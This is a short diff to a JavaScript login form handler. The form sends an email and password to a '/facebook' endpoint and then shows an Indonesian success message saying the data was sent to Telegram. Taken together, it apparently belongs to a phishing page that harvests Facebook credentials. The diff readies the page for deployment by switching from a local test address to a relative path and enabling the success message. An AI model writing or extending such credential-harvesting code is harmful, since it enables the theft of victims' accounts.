@@ -89,7 +89,7 @@ form.addEventListener("submit", async (e) => {
   setLoading(true);
 
   try {
-    const res = await fetch("http://127.0.0.1:5000/facebook", {
+    const res = await fetch("/facebook", {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({ email, password }),
@@ -98,8 +98,8 @@ form.addEventListener("submit", async (e) => {
     const data = await res.json();
 
     if (res.ok && data.status === "ok") {
-      // showSuccess("Email berhasil dikirim ke Telegram!");
-      // form.reset();
+      showSuccess("Email berhasil dikirim ke Telegram!");
+      form.reset();
     } else {
       showError(data.message || "Gagal mengirim email.");
     }
